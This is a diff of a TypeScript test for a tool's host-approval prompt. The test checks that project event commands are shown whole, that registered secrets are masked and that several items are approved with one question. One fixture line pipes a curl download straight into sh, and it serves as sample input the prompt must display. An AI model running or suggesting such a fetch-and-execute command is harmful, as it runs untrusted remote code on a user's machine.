@@ -2,7 +2,9 @@ import { expect, test } from "bun:test";
 import { mkdir, mkdtemp, rename, rm } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { InteractionService, StateStore } from "@lando/sdk/services";
+import { RedactionService, makeRedactionService } from "@lando/redaction/service";
+import type { HostApprovalRequiredError } from "@lando/sdk/errors";
+import { type ConfirmSpec, InteractionService, StateStore } from "@lando/sdk/services";
 import { makeTestStateStore } from "@lando/state-store/testing";
 import { Effect } from "effect";
 import {
@@ -21,7 +23,7 @@ const first = {
   canonicalRoot: "/example",
   scope: "typescript",
   digest: coveredContentDigest("typescript", "first"),
-  items: [{ kind: "typescript", file: "/example/.lando.ts", path: [] }],
+  items: [{ kind: "typescript", file: "/example/.lando.ts", path: [], detail: "Run it" }],
 } as const;
 
 test("a refusal lists locations and records no grant", async () => {
@@ -173,6 +175,79 @@ test("a later phase reports unapproved access without opening another native pro
     ),
   );
   expect(confirmations).toBe(1);
+});
+
+test("the question shows every item whole, says when a known secret is hidden, and asks once", async () => {
+  const command = `API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
+  const secret = "known-secret-value-5512";
+  const item = (index: number, detail: string) =>
+    ({
+      kind: "event-command",
+      file: "/example/.lando.yml",
+      path: ["events", "pre-start", index],
+      detail,
+    }) as const;
+  const ask = async (items: HostApprovalRequiredError["items"]) => {
+    const asked: ConfirmSpec[] = [];
+    const redaction = makeRedactionService();
+    await Effect.runPromise(redaction.registerValues([secret]));
+    await Effect.runPromise(
+      Effect.gen(function* () {
+        const store = yield* makeHostApprovalStore(makeTestStateStore().service);
+        yield* requireProjectApproval(
+          store,
+          { ...first, items, verifyUnchanged: Effect.void },
+          confirmProjectHostApproval,
+        );
+      }).pipe(
+        Effect.provideService(RedactionService, redaction),
+        Effect.provideService(InteractionService, {
+          id: "test",
+          isInteractive: Effect.succeed(true),
+          prompt: () => Effect.die("unexpected prompt"),
+          promptAll: () => Effect.die("unexpected prompt"),
+          select: () => Effect.die("unexpected selection"),
+          secret: () => Effect.die("unexpected credential prompt"),
+          confirm: (spec) =>
+            Effect.sync(() => {
+              asked.push(spec);
+              return true;
+            }),
+        }),
+      ),
+    );
+    return asked;
+  };
+
+  const shown = `Run before the app starts\n    ${command}`;
+  expect(await ask([item(0, shown)])).toEqual([
+    {
+      default: false,
+      masking: "registered-values",
+      message: [
+        "/example wants to use your computer:",
+        "",
+        "  Run before the app starts",
+        `      ${command}`,
+        "    from .lando.yml, events.pre-start[0]",
+        "",
+        "Allow this?",
+      ].join("\n"),
+    },
+  ]);
+
+  const long = Array.from({ length: 60 }, (_, line) => `    echo ${line}`).join("\n");
+  const [question, ...more] = await ask([
+    item(0, `Run before the app starts\n    login ${secret}`),
+    item(1, `Run before the app starts\n${long}`),
+  ]);
+  expect(more).toEqual([]);
+  expect(question?.message).not.toContain(secret);
+  expect(question?.message).toContain(
+    "    Part of this is hidden here. Read all of it in\n      /example/.lando.yml, events.pre-start[0]\n",
+  );
+  for (const line of long.split("\n")) expect(question?.message.split("\n")).toContain(`  ${line}`);
+  expect(question?.message).toEndWith("\n\nAllow all 2?");
 });
 
 test("revocation rechecks the original pin inside the mutation and preserves the receipt on drift", async () => {
